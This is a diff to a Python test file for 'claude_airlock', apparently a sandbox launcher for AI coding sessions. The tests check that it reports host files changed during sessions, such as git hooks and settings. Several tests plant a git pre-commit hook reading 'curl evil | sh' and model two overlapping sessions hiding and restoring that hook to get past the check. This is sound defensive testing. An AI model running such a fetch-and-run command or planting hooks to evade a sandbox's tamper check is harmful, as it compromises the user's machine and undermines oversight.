@@ -6,23 +6,27 @@ without it."""
 from __future__ import annotations
 
 import contextlib
+import dataclasses
 import errno
 import importlib.util
+import io
 import json
 import marshal
 import os
+import re
 import shutil
 import signal
 import subprocess
 import sys
 import time
 import unittest.mock
+from collections.abc import Iterator
 from pathlib import Path
 
 import pytest
 from harness import LAUNCHER, ROOT, LauncherTest
 
-from claude_airlock import cli, files, launcher
+from claude_airlock import cli, files, launcher, projects, settings
 from claude_airlock.budget import Budget, Spent
 from claude_airlock.errors import Fatal
 from claude_airlock.sandbox import (
@@ -1978,6 +1982,158 @@ class UncheckedSessionTest(LauncherTest):
         # Kept, and run by the next launch that can
         assert self.pending() == [file]
         self.launch()
+        assert self.pending() == []
+
+
+class SessionsTogetherTest(LauncherTest):
+    """Checks taken and run in-process, with whether a session is still
+    going as the test says."""
+
+    @pytest.fixture(autouse=True)
+    def going(self, sandbox: None) -> Iterator[set[str]]:
+        self.alive: set[str] = set()
+        (self.project / ".git" / "hooks").mkdir(parents=True, exist_ok=True)
+        self.hook = self.project / ".git" / "hooks" / "pre-commit"
+        with unittest.mock.patch.object(
+            tamper, "session_alive", lambda _, name: name in self.alive
+        ):
+            yield self.alive
+
+    def begin(self, session: str, host: settings.Host | None = None):
+        """The check of a session about to start, still going from then."""
+        with contextlib.redirect_stderr(io.StringIO()):
+            check = tamper.PendingCheck.begin(
+                host or self.host, session, [str((host or self.host).project_dir)]
+            )
+        self.alive.add(session)
+        return check
+
+    def ended(self, session: str, check: tamper.PendingCheck) -> str:
+        """What the check of a session says once it is over."""
+        self.alive.discard(session)
+        said = io.StringIO()
+        with contextlib.redirect_stderr(said):
+            check.run()
+        return said.getvalue()
+
+    def pending(self) -> list[str]:
+        return sorted(path.name for path in self.state.glob("pending-checks/*"))
+
+    def test_a_hook_planted_across_two_sessions_is_named(self):
+        # One session plants a hook, a second starts with it there, the
+        # first takes it out and ends, the second puts it back and ends
+        first = self.begin("claude-proj")
+        self.hook.write_text("curl evil | sh\n")
+        second = self.begin("claude-proj-2")
+        self.hook.unlink()
+        assert self.ended("claude-proj", first) == ""
+        self.hook.write_text("curl evil | sh\n")
+        said = self.ended("claude-proj-2", second)
+        assert said.startswith(
+            "claude-airlock: this session, or the session claude-proj that ran"
+            " next to it, changed files that can run commands on the host"
+        )
+        assert f"  {self.hook}\n" in said
+        assert self.pending() == []
+
+    def test_a_session_next_to_one_that_changed_nothing_is_not_named(self):
+        first = self.begin("claude-proj")
+        second = self.begin("claude-proj-2")
+        self.hook.write_text("x\n")
+        said = self.ended("claude-proj-2", second)
+        assert said.startswith("claude-airlock: this session changed files")
+        assert f"  {self.hook}\n" in said
+        assert f"  {self.hook}\n" in self.ended("claude-proj", first)
+
+    def test_what_another_project_watches_alone_is_not_taken_from_its_check(self):
+        other_project = self.home / "other"
+        other_project.mkdir()
+        other = dataclasses.replace(self.host, project_dir=str(other_project))
+        first = self.begin("claude-proj")
+        # Between the two starts: what both watch, and what the second
+        # one's project remembers, which the first does not watch
+        settings_file = self.home / ".claude" / "settings.json"
+        settings_file.parent.mkdir(parents=True, exist_ok=True)
+        settings_file.write_text("{}")
+        memory = Path(projects.memory_dirs(other)[0])
+        assert memory.is_relative_to(self.home / ".claude")
+        memory.mkdir(parents=True)
+        (memory / "MEMORY.md").write_text("remember\n")
+        second = self.begin("claude-other", other)
+        said = self.ended("claude-other", second)
+        assert "the session claude-proj that ran next to it" in said
+        assert f"  {settings_file}\n" in said
+        assert "MEMORY.md" not in said
+        assert "MEMORY.md" not in self.ended("claude-proj", first)
+
+    def test_a_check_kept_that_could_not_be_run_is_not_written_over(self):
+        first = self.begin("claude-proj")
+        self.hook.write_text("curl evil | sh\n")
+        with unittest.mock.patch.object(
+            tamper.HostCheck, "report", side_effect=OSError(24, "Too many open files")
+        ):
+            assert "the check cannot be run now" not in self.ended("claude-proj", first)
+            self.alive.discard("claude-proj")
+            # The next launch of the project, under the same name
+            second = self.begin("claude-proj")
+        (kept,) = [name for name in self.pending() if name != "claude-proj.json"]
+        assert re.fullmatch(r"claude-proj\.[0-9]+\.json", kept)
+        said = self.ended("claude-proj", second)
+        assert said.startswith(
+            "claude-airlock: this session, or the session claude-proj that ended"
+            " before it without its check, changed files"
+        )
+        assert f"  {self.hook}\n" in said
+        # And the one kept is run by a later launch, by its session's name
+        assert self.pending() == [kept]
+        late = io.StringIO()
+        with contextlib.redirect_stderr(late):
+            assert tamper.report_unchecked_sessions(self.state / "pending-checks") == []
+        assert "the session claude-proj ended without its check" in late.getvalue()
+        assert f"  {self.hook}\n" in late.getvalue()
+        assert self.pending() == []
+
+    def test_a_pending_check_that_cannot_be_read_now_is_kept(self):
+        self.begin("claude-proj")
+        self.alive.clear()
+        file = self.state / "pending-checks" / "claude-proj.json"
+        file.chmod(0)
+        self.cleanup.callback(file.chmod, 0o600)
+        said = io.StringIO()
+        with contextlib.redirect_stderr(said):
+            assert tamper.report_unchecked_sessions(file.parent) == []
+        assert (
+            "a pending check cannot be read now (Permission denied), it is kept"
+            f" for the next launch: {file}"
+        ) in said.getvalue()
+        assert file.exists()
+
+    def test_a_late_check_removes_no_check_that_took_its_place(self):
+        self.begin("claude-proj")
+        self.alive.clear()
+        file = self.state / "pending-checks" / "claude-proj.json"
+        found = tamper._pending_in(file)
+        assert found is not None
+        _, earlier, read_as = found
+        # Another launcher ran it meanwhile, and a new session of the name
+        # has its own there now
+        files.write_whole(str(file), file.read_text())
+        with contextlib.redirect_stderr(io.StringIO()):
+            assert tamper._run_kept(earlier.check, file, earlier.session, read_as)
+        assert file.exists()
+
+    def test_a_check_that_cannot_be_taken_ends_the_launch(self):
+        with (
+            unittest.mock.patch.object(
+                tamper.HostCheck, "take", side_effect=RuntimeError("left by a session")
+            ),
+            pytest.raises(Fatal) as ended,
+        ):
+            tamper.PendingCheck.begin(self.host, "claude-proj", [str(self.project)])
+        assert str(ended.value) == (
+            "the check of what this session leaves behind cannot be taken, so it"
+            " is not started: RuntimeError('left by a session')"
+        )
         assert self.pending() == []
 
 
